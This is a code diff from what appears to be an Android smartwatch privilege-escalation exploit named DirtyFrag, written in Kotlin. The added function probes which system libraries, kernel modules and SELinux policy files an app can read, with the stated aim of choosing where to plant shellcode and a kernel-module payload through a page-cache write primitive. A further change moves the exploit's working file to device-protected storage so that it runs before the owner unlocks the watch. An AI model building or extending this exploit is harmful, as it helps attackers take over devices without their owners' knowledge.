@@ -61,8 +61,49 @@ object DirtyFrag {
      *
      *   df-probe rc=0 old=4141... after=444952... ok=true
      */
+    /** What this app can actually open, measured rather than assumed.
+     *  The page-cache primitive only reaches files we can open read-only, so the
+     *  carrier for the next stage (libc++ shellcode, the .ko blob) has to come
+     *  out of this list.  SELinux rules alone are not enough: `allow
+     *  untrusted_app vendor_file dir { read open }` is about directories, and
+     *  whether the file class is granted through an attribute is exactly what
+     *  nobody should be guessing at.
+     */
+    fun readable(): String {
+        val paths = listOf(
+            "/system/lib/libc++.so",
+            "/system/lib/libbase.so",
+            "/vendor/lib/libbinderdebug.so",
+            "/vendor/lib/modules/adsp_loader_dlkm.ko",
+            "/apex/com.android.runtime/bin/crash_dump32",
+            "/system/etc/selinux/plat_sepolicy.cil",
+        )
+        val sb = StringBuilder("df-read")
+        for (p in paths) {
+            val r = runCatching {
+                java.io.FileInputStream(p).use { ins ->
+                    val b = ByteArray(4)
+                    val n = ins.read(b)
+                    "ok:$n"
+                }
+            }.getOrElse { "${it.javaClass.simpleName}" }
+            sb.append(' ').append(p.substringAfterLast('/')).append('=').append(r)
+        }
+        Log.i(TAG, sb.toString())
+        return sb.toString()
+    }
+
     fun probe(ctx: Context): String {
-        val f = File(ctx.filesDir, "dftest.bin")
+        // DEVICE-PROTECTED storage, not ctx.filesDir.  Right after a reboot the
+        // watch is still locked, so credential-encrypted /data/user/0 does not
+        // exist yet and creating the test file there fails with ENOENT --
+        // measured 21:41 on the first clean-boot run, which killed the thread
+        // before it reached the interesting part.  DE storage is available
+        // before unlock, and the exploit must not depend on the user having
+        // unlocked anyway.
+        val de = ctx.createDeviceProtectedStorageContext()
+        val f = File(de.filesDir, "dftest.bin")
+        de.filesDir.mkdirs()
         // 64 KiB, and we patch 8 KiB in: a small file on this device lives
         // INLINE in the f2fs inode (mount shows inline_data), where there is no
         // page-cache page to splice -- measured 21:05, splice() -> EINVAL at
